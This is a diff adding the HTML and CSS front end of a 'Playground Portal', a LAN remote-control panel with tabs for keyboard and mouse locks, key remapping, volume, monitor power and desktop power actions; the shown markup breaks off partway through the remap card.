@@ -1,0 +1,991 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta name="color-scheme" content="dark">
+<title>Playground Portal</title>
+<link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 32 32'%3E%3Crect width='32' height='32' rx='8' fill='%230b1220'/%3E%3Crect x='4' y='9' width='24' height='15' rx='3' fill='none' stroke='%2338bdf8' stroke-width='2'/%3E%3Ccircle cx='12' cy='16.5' r='2.2' fill='%2338bdf8'/%3E%3Ccircle cx='20' cy='16.5' r='2.2' fill='%23a78bfa'/%3E%3C/svg%3E">
+<style>
+:root{
+  color-scheme:dark;
+  --bg:#070b14; --panel:#0e1524; --card:#101828;
+  --line:rgba(148,163,184,.14); --line2:rgba(148,163,184,.22);
+  --txt:#e7edf7; --mut:#93a0b4; --dim:#5d6b82;
+  --acc:#38bdf8; --acc2:#a78bfa; --ok:#34d399; --warn:#fbbf24; --bad:#fb7185;
+  --rad:16px; --mono:"Cascadia Code",Consolas,"Courier New",monospace;
+}
+*,*::before,*::after{box-sizing:border-box}
+html{scrollbar-color:#2a3650 transparent}
+body{
+  margin:0;font:14px/1.45 "Segoe UI Variable Text","Segoe UI",system-ui,sans-serif;color:var(--txt);
+  background:
+    radial-gradient(900px 500px at 8% -6%,rgba(56,189,248,.09),transparent 60%),
+    radial-gradient(900px 600px at 96% 108%,rgba(167,139,250,.08),transparent 60%),
+    var(--bg);
+  min-height:100vh;
+}
+::selection{background:rgba(56,189,248,.3)}
+::-webkit-scrollbar{width:10px;height:10px}
+::-webkit-scrollbar-thumb{background:#26314a;border-radius:8px;border:2px solid var(--bg)}
+::-webkit-scrollbar-thumb:hover{background:#354a6b}
+::-webkit-scrollbar-track{background:transparent}
+a{color:var(--acc)}
+button{font:inherit;color:inherit;background:none;border:0;cursor:pointer}
+input,select,textarea{font:inherit;color:var(--txt)}
+.ic{flex:none;display:inline-block;vertical-align:-2px}
+
+/* ---------- header ---------- */
+.hdr{position:sticky;top:0;z-index:40;backdrop-filter:blur(14px);-webkit-backdrop-filter:blur(14px);
+  background:rgba(9,13,23,.82);border-bottom:1px solid var(--line)}
+.hdr-in{max-width:1280px;margin:0 auto;padding:14px 22px 0}
+.hrow{display:flex;align-items:center;gap:14px;flex-wrap:wrap}
+.logo{width:38px;height:38px;border-radius:11px;display:grid;place-items:center;color:#eaf6ff;
+  background:linear-gradient(135deg,#0ea5e9,#7c3aed);box-shadow:0 4px 18px rgba(56,189,248,.35),inset 0 1px 0 rgba(255,255,255,.25)}
+.logo .ic{width:20px;height:20px}
+.brand h1{margin:0;font-size:17px;letter-spacing:.14em;font-weight:800;line-height:1.1}
+.brand h1 b{background:linear-gradient(90deg,var(--acc),var(--acc2));-webkit-background-clip:text;background-clip:text;color:transparent}
+.brand small{color:var(--dim);font-size:11px;letter-spacing:.22em;text-transform:uppercase}
+.hspace{flex:1}
+.pill{display:inline-flex;align-items:center;gap:8px;padding:6px 12px;border-radius:999px;border:1px solid var(--line);
+  background:rgba(255,255,255,.03);font-size:12px;color:var(--mut)}
+.pill .dot{width:8px;height:8px;border-radius:50%;background:var(--ok);box-shadow:0 0 0 0 rgba(52,211,153,.5);animation:pulse 2.4s infinite}
+@keyframes pulse{0%{box-shadow:0 0 0 0 rgba(52,211,153,.45)}70%{box-shadow:0 0 0 9px rgba(52,211,153,0)}100%{box-shadow:0 0 0 0 rgba(52,211,153,0)}}
+.pill code{font-family:var(--mono);font-size:11.5px;color:var(--txt)}
+
+/* ---------- tabs ---------- */
+.tabnav{display:flex;gap:4px;margin-top:12px;overflow-x:auto;padding-bottom:0;scrollbar-width:none}
+.tabnav::-webkit-scrollbar{display:none}
+.tabbtn{position:relative;display:inline-flex;align-items:center;gap:8px;padding:10px 16px 12px;border-radius:12px 12px 0 0;
+  color:var(--mut);font-size:13.5px;font-weight:600;letter-spacing:.02em;border:1px solid transparent;border-bottom:0;white-space:nowrap;transition:.18s}
+.tabbtn:hover{color:var(--txt);background:rgba(255,255,255,.03)}
+.tabbtn.on{color:var(--txt);background:linear-gradient(180deg,rgba(56,189,248,.10),rgba(56,189,248,.03));border-color:var(--line) ;border-bottom:1px solid var(--bg)}
+.tabbtn.on::after{content:"";position:absolute;left:14%;right:14%;bottom:-1px;height:2px;border-radius:2px;
+  background:linear-gradient(90deg,var(--acc),var(--acc2));box-shadow:0 -1px 10px rgba(56,189,248,.5)}
+.tabbtn .ic{width:15px;height:15px}
+
+/* ---------- layout / cards ---------- */
+.wrap{max-width:1280px;margin:0 auto;padding:22px}
+.panel{display:none;animation:fadein .25s ease}
+.panel.on{display:block}
+@keyframes fadein{from{opacity:0;transform:translateY(4px)}to{opacity:1;transform:none}}
+.grid{display:grid;gap:16px}
+.g2{grid-template-columns:1fr 1fr}.g3{grid-template-columns:repeat(3,1fr)}
+@media(max-width:1000px){.g2,.g3{grid-template-columns:1fr}}
+.card{background:linear-gradient(180deg,rgba(255,255,255,.045),rgba(255,255,255,.015));border:1px solid var(--line);
+  border-radius:var(--rad);padding:18px;box-shadow:inset 0 1px 0 rgba(255,255,255,.04),0 10px 30px rgba(0,0,0,.25)}
+.card h3{margin:0;font-size:14.5px}
+.sec-title{display:flex;align-items:center;gap:9px;margin:-2px 0 14px;color:var(--txt);font-weight:700;font-size:13px;
+  letter-spacing:.1em;text-transform:uppercase}
+.sec-title .ic{width:16px;height:16px;color:var(--acc)}
+.sec-title::after{content:"";flex:1;height:1px;background:linear-gradient(90deg,var(--line2),transparent)}
+.sub{color:var(--mut);font-size:12.5px}
+.mut{color:var(--mut)}.mono{font-family:var(--mono)}
+.row{display:flex;align-items:center;gap:10px;flex-wrap:wrap}
+
+/* ---------- buttons / inputs ---------- */
+.btn{display:inline-flex;align-items:center;gap:8px;padding:9px 14px;border-radius:10px;border:1px solid var(--line2);
+  background:rgba(255,255,255,.04);font-size:13px;font-weight:600;color:var(--txt);transition:.15s;user-select:none}
+.btn:hover{background:rgba(255,255,255,.08);border-color:var(--line2);transform:translateY(-1px)}
+.btn:active{transform:translateY(1px)}
+.btn .ic{width:14px;height:14px}
+.btn.acc{background:linear-gradient(135deg,rgba(56,189,248,.22),rgba(56,189,248,.08));border-color:rgba(56,189,248,.4)}
+.btn.acc:hover{box-shadow:0 0 18px rgba(56,189,248,.25);border-color:var(--acc)}
+.btn.danger{background:linear-gradient(135deg,rgba(251,113,133,.18),rgba(251,113,133,.06));border-color:rgba(251,113,133,.35);color:#ffd9df}
+.btn.danger:hover{box-shadow:0 0 18px rgba(251,113,133,.22)}
+.btn.ok{background:linear-gradient(135deg,rgba(52,211,153,.18),rgba(52,211,153,.06));border-color:rgba(52,211,153,.35)}
+.btn.xs{padding:4px 9px;font-size:11.5px;border-radius:8px}
+.btn.on{border-color:var(--acc);box-shadow:0 0 0 1px rgba(56,189,248,.3),0 0 14px rgba(56,189,248,.2)}
+.inp,input[type=text],input[type=search]{width:100%;padding:9px 12px;border-radius:10px;border:1px solid var(--line2);
+  background:#0b111f;outline:none;transition:.15s}
+.inp:focus,textarea:focus,select:focus{border-color:var(--acc);box-shadow:0 0 0 3px rgba(56,189,248,.18)}
+select{padding:9px 10px;border-radius:10px;border:1px solid var(--line2);background:#0b111f;outline:none}
+textarea{width:100%;min-height:96px;padding:11px 13px;border-radius:10px;border:1px solid var(--line2);background:#0b111f;
+  outline:none;resize:vertical;font-family:var(--mono);font-size:12.5px;line-height:1.5}
+input[type=checkbox]{width:15px;height:15px;accent-color:var(--acc)}
+input[type=range]{-webkit-appearance:none;width:100%;height:6px;border-radius:99px;background:#1c2740;outline:none}
+input[type=range]::-webkit-slider-thumb{-webkit-appearance:none;width:18px;height:18px;border-radius:50%;cursor:pointer;
+  background:linear-gradient(135deg,var(--acc),#0ea5e9);border:2px solid #0b111f;box-shadow:0 0 10px rgba(56,189,248,.5)}
+input[type=range]::-moz-range-thumb{width:16px;height:16px;border-radius:50%;background:var(--acc);border:2px solid #0b111f}
+
+/* ---------- tiles ---------- */
+.tiles{display:grid;grid-template-columns:repeat(auto-fill,minmax(178px,1fr));gap:12px}
+.tile{position:relative;display:flex;align-items:center;gap:12px;padding:14px;border-radius:13px;text-align:left;width:100%;
+  border:1px solid var(--line);background:linear-gradient(180deg,rgba(255,255,255,.05),rgba(255,255,255,.02));transition:.16s}
+.tile:hover{border-color:var(--line2);transform:translateY(-2px);box-shadow:0 8px 22px rgba(0,0,0,.3)}
+.tile:active{transform:scale(.97)}
+.tile .ib{width:40px;height:40px;border-radius:11px;display:grid;place-items:center;flex:none;color:var(--acc);
+  background:rgba(56,189,248,.1);border:1px solid rgba(56,189,248,.2)}
+.tile .ib .ic{width:18px;height:18px}
+.tile.v .ib{color:var(--acc2);background:rgba(167,139,250,.1);border-color:rgba(167,139,250,.2)}
+.tile.r .ib{color:var(--bad);background:rgba(251,113,133,.1);border-color:rgba(251,113,133,.22)}
+.tile.g .ib{color:var(--ok);background:rgba(52,211,153,.1);border-color:rgba(52,211,153,.22)}
+.tile.y .ib{color:var(--warn);background:rgba(251,191,36,.1);border-color:rgba(251,191,36,.22)}
+.tile b{display:block;font-size:13.5px}
+.tile small{display:block;color:var(--mut);font-size:11.5px;margin-top:2px;line-height:1.3}
+.tile.on{border-color:rgba(56,189,248,.55);background:linear-gradient(180deg,rgba(56,189,248,.13),rgba(56,189,248,.04));
+  box-shadow:0 0 0 1px rgba(56,189,248,.25),0 0 22px rgba(56,189,248,.15)}
+
+/* ---------- keyboard ---------- */
+.kbwrap{overflow-x:auto;padding-bottom:6px}
+.kbrow{display:flex;gap:6px;margin-bottom:7px;min-width:1080px}
+.key{flex:1 1 0;min-width:34px;height:42px;border-radius:9px;display:grid;place-items:center;padding:0 6px;
+  font-size:11.5px;font-weight:600;color:#cdd8ea;user-select:none;
+  background:linear-gradient(180deg,#1d2740,#151d30);border:1px solid rgba(148,163,184,.16);
+  box-shadow:inset 0 1px 0 rgba(255,255,255,.09),0 2px 0 rgba(0,0,0,.4),0 7px 14px rgba(0,0,0,.3);transition:.12s}
+.key:hover{color:#fff;border-color:rgba(148,163,184,.35);transform:translateY(-1px)}
+.key:active{transform:translateY(1px);box-shadow:inset 0 1px 2px rgba(0,0,0,.5)}
+.key.on{color:#eaf7ff;background:linear-gradient(180deg,#0ea5e9,#0369a1);border-color:#38bdf8;
+  box-shadow:inset 0 1px 0 rgba(255,255,255,.3),0 0 16px rgba(56,189,248,.45)}
+.key.w-15{flex:0 0 56px}.key.w-20{flex:0 0 74px}.key.w-25{flex:0 0 98px}
+.key.w-space{flex:3 1 0}
+.gap{flex:.55;min-width:6px}
+.mgrid{display:flex;gap:10px;flex-wrap:wrap}
+.mbtn{flex:1 1 120px;display:flex;align-items:center;justify-content:center;gap:9px;height:46px;border-radius:11px;font-weight:600;font-size:12.5px;
+  background:linear-gradient(180deg,#1d2740,#151d30);border:1px solid rgba(148,163,184,.16);color:#cdd8ea;transition:.14s}
+.mbtn:hover{transform:translateY(-1px);border-color:rgba(148,163,184,.35)}
+.mbtn.on{background:linear-gradient(180deg,#7c3aed,#5b21b6);border-color:#a78bfa;color:#fff;box-shadow:0 0 16px rgba(167,139,250,.4)}
+
+/* ---------- badges / tables ---------- */
+.b{display:inline-flex;align-items:center;gap:6px;padding:3.5px 10px;border-radius:999px;font-size:11px;font-weight:600;
+  border:1px solid var(--line2);background:rgba(255,255,255,.04);color:var(--mut)}
+.b.ok{color:#8ff0c3;border-color:rgba(52,211,153,.4);background:rgba(52,211,153,.1)}
+.b.warn{color:#ffe2a6;border-color:rgba(251,191,36,.4);background:rgba(251,191,36,.08)}
+.b.bad{color:#ffc4cd;border-color:rgba(251,113,133,.4);background:rgba(251,113,133,.09)}
+.tblwrap{overflow:auto;max-height:520px;border:1px solid var(--line);border-radius:12px}
+table.tbl{width:100%;border-collapse:collapse;font-size:12.8px}
+.tbl th{position:sticky;top:0;z-index:2;background:#131b2e;text-align:left;padding:9px 12px;color:var(--mut);
+  font-size:11px;letter-spacing:.08em;text-transform:uppercase;border-bottom:1px solid var(--line)}
+.tbl td{padding:7.5px 12px;border-top:1px solid rgba(148,163,184,.07);vertical-align:middle}
+.tbl tbody tr:hover td{background:rgba(255,255,255,.03)}
+.tbl .num{text-align:right;font-family:var(--mono);font-size:11.5px;color:var(--mut);white-space:nowrap}
+.tbl .acts{display:flex;gap:6px;justify-content:flex-end}
+
+/* ---------- perf ---------- */
+.perfgrid{display:grid;grid-template-columns:repeat(auto-fit,minmax(280px,1fr));gap:14px}
+.pcard{border:1px solid var(--line);border-radius:13px;padding:13px 15px;background:rgba(255,255,255,.03)}
+.pcard .ph{display:flex;align-items:center;justify-content:space-between;gap:8px;margin-bottom:4px}
+.pcard .ph b{font-size:13px}
+.pcard .big{font-size:26px;font-weight:800;line-height:1.1}
+.pcard canvas{width:100%;height:74px;display:block}
+.pmeta{color:var(--dim);font-size:11px;margin-top:5px;min-height:14px}
+
+/* ---------- file explorer ---------- */
+.fbar{display:flex;gap:8px;flex-wrap:wrap;align-items:center}
+.bmk{display:inline-flex;align-items:center;gap:6px;padding:5.5px 11px;border-radius:999px;font-size:12px;color:var(--mut);
+  border:1px solid var(--line);background:rgba(255,255,255,.03);transition:.14s;white-space:nowrap}
+.bmk:hover{color:var(--txt);border-color:var(--line2)}
+.bmk.on{color:#eaf7ff;border-color:rgba(56,189,248,.5);background:rgba(56,189,248,.12)}
+.frow{display:flex;align-items:center;gap:11px;padding:8px 12px;border-top:1px solid rgba(148,163,184,.07);transition:.1s}
+.frow:hover{background:rgba(255,255,255,.03)}
+.frow .fic{width:34px;height:34px;border-radius:9px;display:grid;place-items:center;flex:none;color:var(--acc);
+  background:rgba(56,189,248,.09);border:1px solid rgba(56,189,248,.16)}
+.frow .fic.dir{color:var(--warn);background:rgba(251,191,36,.09);border-color:rgba(251,191,36,.18)}
+.frow .fn{flex:1;min-width:0;text-align:left}
+.frow .fn b{font-weight:600;font-size:13px;display:block;overflow:hidden;text-overflow:ellipsis;white-space:nowrap}
+.frow .fn small{color:var(--dim);font-size:11px;font-family:var(--mono)}
+.frow .fa{display:flex;gap:5px;opacity:.55;transition:.14s}
+.frow:hover .fa{opacity:1}
+
+/* ---------- dropzone / modal / toast ---------- */
+.dz{border:1.6px dashed rgba(148,163,184,.28);border-radius:14px;padding:26px 18px;text-align:center;color:var(--mut);transition:.16s}
+.dz:hover,.dz.over{border-color:var(--acc);background:rgba(56,189,248,.06);color:var(--txt)}
+.dz .ic{width:22px;height:22px;color:var(--acc)}
+.modal{position:fixed;inset:0;z-index:60;display:none;place-items:center;background:rgba(4,7,13,.72);backdrop-filter:blur(7px)}
+.modal.on{display:flex}
+.mbox{width:min(920px,94vw);max-height:88vh;display:flex;flex-direction:column;border-radius:16px;border:1px solid var(--line2);
+  background:#101828;box-shadow:0 30px 80px rgba(0,0,0,.55);animation:fadein .18s ease}
+.mhead{display:flex;align-items:center;gap:10px;padding:13px 16px;border-bottom:1px solid var(--line)}
+.mhead b{flex:1;font-size:13.5px;overflow:hidden;text-overflow:ellipsis;white-space:nowrap}
+.mbody{padding:14px 16px;overflow:auto}
+.mbody img,.mbody video{max-width:100%;border-radius:10px;display:block;margin:0 auto}
+.mbody audio{width:100%}
+#modaltext{min-height:320px}
+.toasts{position:fixed;right:18px;bottom:18px;z-index:70;display:flex;flex-direction:column;gap:9px;max-width:min(420px,90vw)}
+.toast{padding:11px 15px;border-radius:11px;font-size:13px;border:1px solid var(--line2);background:rgba(16,24,40,.92);
+  backdrop-filter:blur(8px);box-shadow:0 10px 30px rgba(0,0,0,.4);animation:toastin .22s ease;border-left:3px solid var(--acc)}
+.toast.bad{border-left-color:var(--bad)}.toast.ok{border-left-color:var(--ok)}
+@keyframes toastin{from{opacity:0;transform:translateY(8px)}to{opacity:1;transform:none}}
+@media(max-width:760px){.hdr-in{padding:12px 14px 0}.wrap{padding:14px}.tiles{grid-template-columns:1fr 1fr}}
+</style>
+</head>
+<body>
+
+<!-- icon sprite -->
+<svg width="0" height="0" style="position:absolute" aria-hidden="true">
+  <symbol id="i-mask" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round"><rect x="3" y="6" width="18" height="13" rx="3"/><circle cx="9" cy="12.5" r="1.4"/><circle cx="15" cy="12.5" r="1.4"/><path d="M7 3v3M17 3v3"/></symbol>
+  <symbol id="i-key" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round"><rect x="2" y="6" width="20" height="12" rx="2"/><path d="M5 10h2M9 10h2M13 10h2M17 10h2M8 14h8"/></symbol>
+  <symbol id="i-mouse" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8"><rect x="6" y="3" width="12" height="18" rx="6"/><path d="M12 7v4"/></symbol>
+  <symbol id="i-vol" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round"><path d="M4 9v6h3l5 4V5L7 9H4z"/><path d="M15.5 8.5a5 5 0 010 7M18.5 6a9 9 0 010 12"/></symbol>
+  <symbol id="i-monitor" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round"><rect x="3" y="4" width="18" height="12" rx="2"/><path d="M9 20h6M12 16v4"/></symbol>
+  <symbol id="i-power" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round"><path d="M12 3v8"/><path d="M6.5 7a8 8 0 109 0"/></symbol>
+  <symbol id="i-play" viewBox="0 0 24 24" fill="currentColor" stroke="none"><path d="M7 5l13 7-13 7z"/></symbol>
+  <symbol id="i-stop" viewBox="0 0 24 24" fill="currentColor" stroke="none"><rect x="6" y="6" width="12" height="12" rx="2"/></symbol>
+  <symbol id="i-upload" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round"><path d="M12 15V4m0 0l-4 4m4-4l4 4"/><path d="M4 15v3a2 2 0 002 2h12a2 2 0 002-2v-3"/></symbol>
+  <symbol id="i-term" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round"><rect x="3" y="4" width="18" height="16" rx="2"/><path d="M7 9l3 3-3 3M12.5 15H17"/></symbol>
+  <symbol id="i-app" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8"><rect x="3" y="3" width="8" height="8" rx="2"/><rect x="13" y="3" width="8" height="8" rx="2"/><rect x="3" y="13" width="8" height="8" rx="2"/><rect x="13" y="13" width="8" height="8" rx="2"/></symbol>
+  <symbol id="i-cpu" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8"><rect x="6" y="6" width="12" height="12" rx="2"/><rect x="10" y="10" width="4" height="4"/><path d="M9 3v3M15 3v3M9 18v3M15 18v3M3 9h3M3 15h3M18 9h3M18 15h3"/></symbol>
+  <symbol id="i-gauge" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round"><path d="M5 17a8 8 0 1114 0"/><path d="M12 13l4-4"/></symbol>
+  <symbol id="i-folder" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8"><path d="M3 7a2 2 0 012-2h5l2 2.5V8h7a2 2 0 012 2v8a2 2 0 01-2 2H5a2 2 0 01-2-2z"/></symbol>
+  <symbol id="i-file" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8"><path d="M6 3h8l4 4v14H6z"/><path d="M14 3v4h4"/></symbol>
+  <symbol id="i-search" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round"><circle cx="10.5" cy="10.5" r="6.5"/><path d="M15.5 15.5L20 20"/></symbol>
+  <symbol id="i-tools" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round"><path d="M4 7h16M4 12h10M4 17h7"/><circle cx="17.5" cy="17" r="3"/><circle cx="9" cy="12" r="0"/></symbol>
+  <symbol id="i-wrench" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round"><path d="M14.5 6.5a4.5 4.5 0 016-6l-3 3 .8 2.7L21 9a4.5 4.5 0 01-6.5 6.5L7 22l-3-3 6.5-7.5z"/></symbol>
+  <symbol id="i-trash" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round"><path d="M4 7h16M9 7V5a1 1 0 011-1h4a1 1 0 011 1v2M7 7l1 13h8l1-13"/></symbol>
+  <symbol id="i-edit" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round"><path d="M5 19L8.5 19 19 8.5a2.1 2.1 0 00-3-3L5.5 15.5z"/></symbol>
+  <symbol id="i-plus" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round"><path d="M12 5v14M5 12h14"/></symbol>
+  <symbol id="i-x" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round"><path d="M6 6l12 12M18 6L6 18"/></symbol>
+  <symbol id="i-copy" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8"><rect x="9" y="9" width="11" height="11" rx="2"/><path d="M5 15V6a2 2 0 012-2h9"/></symbol>
+  <symbol id="i-cut" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8"><circle cx="7" cy="18" r="2.5"/><circle cx="17" cy="18" r="2.5"/><path d="M8.5 16L19 4M15.5 16L5 4"/></symbol>
+  <symbol id="i-paste" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8"><rect x="5" y="7" width="14" height="13" rx="2"/><path d="M9 7V5a2 2 0 012-2h2a2 2 0 012 2v2"/></symbol>
+  <symbol id="i-open" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round"><path d="M14 5h5v5M19 5l-8 8"/><path d="M19 13v5a2 2 0 01-2 2H7a2 2 0 01-2-2V7a2 2 0 012-2h5"/></symbol>
+  <symbol id="i-dl" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round"><path d="M12 4v11m0 0l-4-4m4 4l4-4"/><path d="M4 17v1a2 2 0 002 2h12a2 2 0 002-2v-1"/></symbol>
+  <symbol id="i-zip" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8"><rect x="5" y="4" width="14" height="16" rx="2"/><path d="M11 4v3M13 7h-2V4"/><circle cx="12" cy="13" r="2"/></symbol>
+  <symbol id="i-eye" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8"><path d="M2 12s3.5-6.5 10-6.5S22 12 22 12s-3.5 6.5-10 6.5S2 12 2 12z"/><circle cx="12" cy="12" r="2.8"/></symbol>
+</svg>
+
+<!-- ================= header ================= -->
+<header class="hdr">
+  <div class="hdr-in">
+    <div class="hrow">
+      <div class="logo"><svg class="ic"><use href="#i-mask"/></svg></div>
+      <div class="brand"><h1><b>PLAYGROUND</b> PORTAL</h1><small>input control &middot; media &middot; files</small></div>
+      <div class="hspace"></div>
+      <span class="pill" id="hdr-status"><span class="dot"></span><span id="hdr-stat-txt">online</span></span>
+      <span class="pill mono" id="lan-chip" title="LAN address">&#8203;<code id="lan-ip">__LAN__</code></span>
+      <button class="btn acc" id="release-top"><svg class="ic"><use href="#i-x"/></svg>Release All</button>
+      <button class="btn danger" id="quit" title="Quit portal server"><svg class="ic"><use href="#i-power"/></svg>Quit</button>
+    </div>
+    <nav class="tabnav" id="tabnav">
+      <button class="tabbtn on" data-tab="dash"><svg class="ic"><use href="#i-gauge"/></svg>Dashboard</button>
+      <button class="tabbtn" data-tab="kb"><svg class="ic"><use href="#i-key"/></svg>Keyboard &amp; Mouse</button>
+      <button class="tabbtn" data-tab="media"><svg class="ic"><use href="#i-play"/></svg>Media &amp; Commands</button>
+      <button class="tabbtn" data-tab="proc"><svg class="ic"><use href="#i-cpu"/></svg>Processes &amp; Monitor</button>
+      <button class="tabbtn" data-tab="files"><svg class="ic"><use href="#i-folder"/></svg>Files</button>
+      <button class="tabbtn" data-tab="tools"><svg class="ic"><use href="#i-wrench"/></svg>Tools</button>
+    </nav>
+  </div>
+</header>
+
+<main class="wrap">
+<!-- ================= DASHBOARD ================= -->
+<section class="panel on" id="tab-dash">
+  <div class="grid g2">
+    <div class="card">
+      <div class="sec-title"><svg class="ic"><use href="#i-key"/></svg>Quick Input Locks</div>
+      <div class="tiles">
+        <button class="tile" id="tile-allkb" data-all="keyboard"><span class="ib"><svg class="ic"><use href="#i-key"/></svg></span><span><b>All Keyboard</b><small>hold every key at once</small></span></button>
+        <button class="tile v" id="tile-allms" data-all="mouse"><span class="ib"><svg class="ic"><use href="#i-mouse"/></svg></span><span><b>All Mouse</b><small>freeze cursor + buttons</small></span></button>
+      </div>
+      <p class="sub" style="margin:12px 0 0">Individual keys live in the Keyboard &amp; Mouse tab. Held inputs glow there and here.</p>
+    </div>
+
+    <div class="card">
+      <div class="sec-title"><svg class="ic"><use href="#i-vol"/></svg>Audio &amp; Display</div>
+      <div class="row" style="margin-bottom:12px">
+        <input type="range" id="vol" min="0" max="100" step="1" value="50" style="flex:1">
+        <b id="volnum" class="mono" style="min-width:48px;text-align:right">--%</b>
+      </div>
+      <div class="row">
+        <button class="btn xs" id="voldown">&minus; Vol</button>
+        <button class="btn xs" id="volup">+ Vol</button>
+        <button class="btn xs" id="mute"><svg class="ic"><use href="#i-vol"/></svg>Mute <span class="b" id="mutestate">--</span></button>
+      </div>
+      <hr style="border:0;border-top:1px solid var(--line);margin:14px 0">
+      <div class="row">
+        <span class="sub">Monitor power</span>
+        <span class="b" id="screenstate">--</span>
+        <button class="btn xs" id="screenoff"><svg class="ic"><use href="#i-monitor"/></svg>Screen Off</button>
+        <button class="btn xs" id="screenon"><svg class="ic"><use href="#i-monitor"/></svg>Screen On</button>
+      </div>
+    </div>
+
+    <div class="card">
+      <div class="sec-title"><svg class="ic"><use href="#i-power"/></svg>Desktop &amp; Power</div>
+      <div class="tiles" style="grid-template-columns:repeat(auto-fill,minmax(150px,1fr))">
+        <button class="tile g" id="act-desktop"><span class="ib"><svg class="ic"><use href="#i-app"/></svg></span><span><b>Show Desktop</b><small>minimize all windows</small></span></button>
+        <button class="tile y" id="act-taskbar"><span class="ib"><svg class="ic"><use href="#i-term"/></svg></span><span><b>Task View</b><small>open task view</small></span></button>
+        <button class="tile" id="act-lock"><span class="ib"><svg class="ic"><use href="#i-mask"/></svg></span><span><b>Lock Screen</b><small>windows + lock</small></span></button>
+        <button class="tile r" id="act-logout"><span class="ib"><svg class="ic"><use href="#i-x"/></svg></span><span><b>Sign Out</b><small>log off session</small></span></button>
+        <button class="tile v" id="act-sleep"><span class="ib"><svg class="ic"><use href="#i-power"/></svg></span><span><b>Sleep</b><small>suspend machine</small></span></button>
+        <button class="tile r" id="act-restart"><span class="ib"><svg class="ic"><use href="#i-play"/></svg></span><span><b>Restart</b><small>reboot now</small></span></button>
+        <button class="tile r" id="act-shutdown"><span class="ib"><svg class="ic"><use href="#i-stop"/></svg></span><span><b>Shut Down</b><small>power off</small></span></button>
+      </div>
+    </div>
+
+    <div class="card">
+      <div class="sec-title"><svg class="ic"><use href="#i-play"/></svg>Active Playback &amp; Safety</div>
+      <div id="dash-play" style="padding:4px 0 12px" class="sub">&mdash;</div>
+      <div class="row">
+        <button class="btn acc" id="release"><svg class="ic"><use href="#i-x"/></svg>Release All Inputs</button>
+        <span class="sub">clears every held key, mouse button and remap latch in one shot</span>
+      </div>
+    </div>
+  </div>
+</section>
+
+<!-- ================= KEYBOARD & MOUSE ================= -->
+<section class="panel" id="tab-kb">
+  <div class="grid g2">
+    <div class="card" style="grid-column:1/-1">
+      <div class="sec-title"><svg class="ic"><use href="#i-key"/></svg>Keyboard</div>
+      <p class="sub" style="margin:-6px 0 12px">Click a key to toggle it. Held keys stay lit &mdash; press the same key again (or Release All) to let go.</p>
+      <div class="kbwrap"><div id="kbgrid"></div></div>
+    </div>
+    <div class="card" style="grid-column:1/-1">
+      <div class="sec-title"><svg class="ic"><use href="#i-tools"/></svg>Media &amp; Browser Keys</div>
+      <div class="row" id="extrakg"></div>
+    </div>
+    <div class="card">
+      <div class="sec-title"><svg class="ic"><use href="#i-mouse"/></svg>Mouse Buttons</div>
+      <div class="mgrid" id="mousegrid"></div>
+    </div>
+    <div class="card">
+      <div class="sec-title"><svg class="ic"><use href="#i-edit"/></svg>Remap Keys</div>
+      <div class="row" style="margin-bottom:8px">
+        <input type="text" id="rkfrom" placeholder="from (e.g. A)" style="flex:1;min-width:90px">
+        <span class="mut">&rarr;</span>
+        <input type="text" id="rkto" placeholder="to (e.g. B)" style="flex:1;min-width:90px">
+      </div>
+      <div class="row"><button class="btn acc xs" id="rkadd"><svg class="ic"><use href="#i-plus"/></svg>Add key remap</button><button class="btn danger xs" id="rkclear"><svg class="ic"><use href="#i-trash"/></svg>Clear all remaps</button></div>
+      <hr style="border:0;border-top:1px solid var(--line);margin:14px 0">
+      <div class="sec-title" style="font-size:12px"><svg class="ic"><use href="#i-mouse"/></svg>Remap Mouse</div>
+      <div class="row" style="margin-bottom:8px">
+        <input type="text" id="rmfrom" placeholder="from (left)" style="flex:1;min-width:90px">
+        <span class="mut">&rarr;</span>
+        <input type="text" id="rmto" placeholder="to (right)" style="flex:1;min-width:90px">
+      </div>
+      <button class="btn acc xs" id="rmadd"><svg class="ic"><use href="#i-plus"/></svg>Add mouse remap</button>
+      <hr style="border:0;border-top:1px solid var(--line);margin:14px 0">
